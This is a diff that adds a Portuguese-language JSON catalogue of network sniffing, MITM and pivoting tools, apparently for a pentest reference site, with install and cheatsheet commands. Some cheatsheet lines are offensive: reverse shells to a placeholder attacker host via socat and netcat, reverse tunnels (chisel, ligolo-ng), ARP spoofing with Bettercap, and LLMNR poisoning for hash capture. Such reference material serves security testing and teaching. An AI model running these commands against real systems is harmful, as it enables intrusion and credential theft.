@@ -1,0 +1,240 @@
+{
+  "id": "network",
+  "label": "Rede, Sniffing & Pivot",
+  "icon": "🌐",
+  "phase": "network",
+  "tools": [
+    {
+      "slug": "wireshark",
+      "name": "Wireshark",
+      "summary": "Analisador de tráfego de rede com dissecção de protocolos.",
+      "phases": ["network", "forensics"],
+      "platforms": ["linux", "windows", "mac"],
+      "mode": "reference",
+      "url": "https://www.wireshark.org/",
+      "local": "#wireshark",
+      "install": "sudo apt install wireshark",
+      "tags": ["packet-capture", "analysis"],
+      "cheatsheet": [
+        { "title": "Captura em interfaces disponíveis", "cmd": "wireshark -i <interface>" }
+      ]
+    },
+    {
+      "slug": "tshark",
+      "name": "tshark",
+      "summary": "Versão CLI do Wireshark para captura e extração de campos.",
+      "phases": ["network", "forensics"],
+      "platforms": ["linux", "windows", "mac"],
+      "mode": "cli",
+      "url": "https://www.wireshark.org/docs/man-pages/tshark.html",
+      "install": "sudo apt install tshark",
+      "tags": ["packet-capture", "cli"],
+      "cheatsheet": [
+        { "title": "Captura em arquivo", "cmd": "tshark -i <interface> -w captura.pcapng" },
+        { "title": "Extrair campos HTTP", "cmd": "tshark -r captura.pcapng -Y http.request -T fields -e http.host -e http.request.uri" }
+      ]
+    },
+    {
+      "slug": "tcpdump",
+      "name": "tcpdump",
+      "summary": "Captura de pacotes via linha de comando com filtros BPF.",
+      "phases": ["network"],
+      "platforms": ["linux", "mac"],
+      "mode": "cli",
+      "url": "https://www.tcpdump.org/",
+      "install": "sudo apt install tcpdump",
+      "tags": ["packet-capture", "bpf"],
+      "cheatsheet": [
+        { "title": "Tráfego HTTP de um host", "cmd": "tcpdump -i eth0 -nn -A 'host <alvo> and port 80'" }
+      ]
+    },
+    {
+      "slug": "responder",
+      "name": "Responder",
+      "summary": "Envenenamento LLMNR/NBT-NS/mDNS para capturar hashes em LAN.",
+      "phases": ["network", "credentials"],
+      "platforms": ["linux"],
+      "mode": "cli",
+      "url": "https://github.com/lgandx/Responder",
+      "local": "#adattack",
+      "install": "sudo apt install responder",
+      "tags": ["llmnr", "ntlm", "lan"],
+      "cheatsheet": [
+        { "title": "Modo escuta na interface", "cmd": "sudo responder -I eth0 -rdwv" }
+      ]
+    },
+    {
+      "slug": "bettercap",
+      "name": "Bettercap",
+      "summary": "Framework de MITM em tempo real: ARP, DNS, HTTP e Bluetooth.",
+      "phases": ["network"],
+      "platforms": ["linux", "windows", "mac"],
+      "mode": "cli",
+      "url": "https://www.bettercap.org/",
+      "install": "sudo apt install bettercap",
+      "tags": ["mitm", "arp-spoof"],
+      "cheatsheet": [
+        { "title": "Sniff e arp spoof", "cmd": "sudo bettercap -iface eth0 -eval 'set arp.spoof.targets <alvo>; arp.spoof on; net.sniff on'" }
+      ]
+    },
+    {
+      "slug": "mitmproxy",
+      "name": "mitmproxy",
+      "summary": "Proxy HTTP/HTTPS interativo para inspeção e replay de tráfego.",
+      "phases": ["network", "web"],
+      "platforms": ["linux", "windows", "mac"],
+      "mode": "cli",
+      "url": "https://mitmproxy.org/",
+      "install": "pipx install mitmproxy",
+      "tags": ["proxy", "https"],
+      "cheatsheet": [
+        { "title": "Proxy interativo na porta 8080", "cmd": "mitmproxy -p 8080" }
+      ]
+    },
+    {
+      "slug": "socat",
+      "name": "Socat",
+      "summary": "Ponte bidirecional entre sockets, arquivos e portas seriais.",
+      "phases": ["network", "postexploit"],
+      "platforms": ["linux", "mac"],
+      "mode": "cli",
+      "url": "https://www.kali.org/tools/socat/",
+      "install": "sudo apt install socat",
+      "tags": ["relay", "shell"],
+      "cheatsheet": [
+        { "title": "Shell reverso TCP", "cmd": "socat TCP:<atacante>:4444 EXEC:/bin/bash,pty,stderr" }
+      ]
+    },
+    {
+      "slug": "netcat",
+      "name": "Netcat",
+      "summary": "Canivete suíço TCP/IP: banner grab, transferência e shells.",
+      "phases": ["network", "postexploit"],
+      "platforms": ["linux", "windows", "mac"],
+      "mode": "cli",
+      "url": "https://nc110.sourceforge.io/",
+      "install": "sudo apt install netcat-openbsd",
+      "tags": ["tcp", "shell"],
+      "cheatsheet": [
+        { "title": "Banner grab", "cmd": "nc -nv <alvo> 22" },
+        { "title": "Shell reverso (alvo)", "cmd": "nc -e /bin/bash <atacante> 4444" }
+      ]
+    },
+    {
+      "slug": "ncat",
+      "name": "Ncat",
+      "summary": "Netcat moderno do projeto Nmap com TLS e proxy.",
+      "phases": ["network", "postexploit"],
+      "platforms": ["linux", "windows", "mac"],
+      "mode": "cli",
+      "url": "https://nmap.org/ncat/",
+      "install": "sudo apt install ncat",
+      "tags": ["tcp", "tls"],
+      "cheatsheet": [
+        { "title": "Listener com execução de shell", "cmd": "ncat -lvnp 4444 -e /bin/bash" }
+      ]
+    },
+    {
+      "slug": "chisel",
+      "name": "Chisel",
+      "summary": "Túnel TCP/UDP sobre HTTP com SOCKS5, escrito em Go.",
+      "phases": ["network", "postexploit"],
+      "platforms": ["linux", "windows", "mac"],
+      "mode": "cli",
+      "url": "https://github.com/jpillora/chisel",
+      "local": "#pivot",
+      "install": "go install github.com/jpillora/chisel@latest",
+      "tags": ["tunnel", "socks5", "pivot"],
+      "cheatsheet": [
+        { "title": "Servidor", "cmd": "chisel server -p 8000 --reverse" },
+        { "title": "Cliente SOCKS5 reverso", "cmd": "chisel client <atacante>:8000 R:socks" }
+      ]
+    },
+    {
+      "slug": "ligolo-ng",
+      "name": "Ligolo-ng",
+      "summary": "Túnel de pivô com interface TUN, simples e sem root no alvo.",
+      "phases": ["network", "postexploit"],
+      "platforms": ["linux", "windows", "mac"],
+      "mode": "cli",
+      "url": "https://github.com/nicocha30/ligolo-ng",
+      "local": "#pivot",
+      "install": "go install github.com/nicocha30/ligolo-ng/cmd/proxy@latest",
+      "tags": ["tunnel", "pivot", "tun"],
+      "cheatsheet": [
+        { "title": "Proxy do atacante", "cmd": "sudo proxy -selfcert -laddr 0.0.0.0:11601" },
+        { "title": "Agente no alvo", "cmd": "agent -connect <atacante>:11601 -ignore-cert" }
+      ]
+    },
+    {
+      "slug": "proxychains-ng",
+      "name": "Proxychains-ng",
+      "summary": "Força aplicações TCP a sair por proxies SOCKS/HTTP em cadeia.",
+      "phases": ["network", "postexploit"],
+      "platforms": ["linux", "mac"],
+      "mode": "cli",
+      "url": "https://github.com/rofl0r/proxychains-ng",
+      "install": "sudo apt install proxychains4",
+      "tags": ["proxy", "pivot"],
+      "cheatsheet": [
+        { "title": "Rodar comando via cadeia", "cmd": "proxychains4 -f proxychains.conf nmap -sT -Pn <alvo>" }
+      ]
+    },
+    {
+      "slug": "sshuttle",
+      "name": "sshuttle",
+      "summary": "VPN sobre SSH sem necessidade de túnel no servidor remoto.",
+      "phases": ["network", "postexploit"],
+      "platforms": ["linux", "mac"],
+      "mode": "cli",
+      "url": "https://github.com/sshuttle/sshuttle",
+      "install": "sudo apt install sshuttle",
+      "tags": ["vpn", "pivot"],
+      "cheatsheet": [
+        { "title": "Encaminhar sub-rede via host", "cmd": "sshuttle -r user@<alvo> 10.0.0.0/24" }
+      ]
+    },
+    {
+      "slug": "frp",
+      "name": "FRP",
+      "summary": "Túneis reversos rápidos para HTTP, TCP, UDP e SSH.",
+      "phases": ["network", "postexploit"],
+      "platforms": ["linux", "windows", "mac"],
+      "mode": "cli",
+      "url": "https://github.com/fatedier/frp",
+      "install": "https://github.com/fatedier/frp/releases",
+      "tags": ["tunnel", "reverse-proxy"],
+      "cheatsheet": [
+        { "title": "Iniciar cliente com config", "cmd": "frpc -c frpc.toml" }
+      ]
+    },
+    {
+      "slug": "ngrok",
+      "name": "ngrok",
+      "summary": "Exposição de serviços locais pela internet com túnel seguro.",
+      "phases": ["network"],
+      "platforms": ["linux", "windows", "mac"],
+      "mode": "cli",
+      "url": "https://ngrok.com/",
+      "install": "https://ngrok.com/download",
+      "tags": ["tunnel", "expose"],
+      "cheatsheet": [
+        { "title": "Expor porta local", "cmd": "ngrok http 8080" }
+      ]
+    },
+    {
+      "slug": "iodine",
+      "name": "iodine",
+      "summary": "Túnel IPv4 sobre consultas DNS, útil quando só DNS passa.",
+      "phases": ["network", "postexploit"],
+      "platforms": ["linux", "mac"],
+      "mode": "cli",
+      "url": "https://code.kryo.se/iodine/",
+      "install": "sudo apt install iodine",
+      "tags": ["dns-tunnel", "pivot"],
+      "cheatsheet": [
+        { "title": "Cliente DNS", "cmd": "sudo iodine -f -P pass <ns.alvo>" }
+      ]
+    }
+  ]
+}
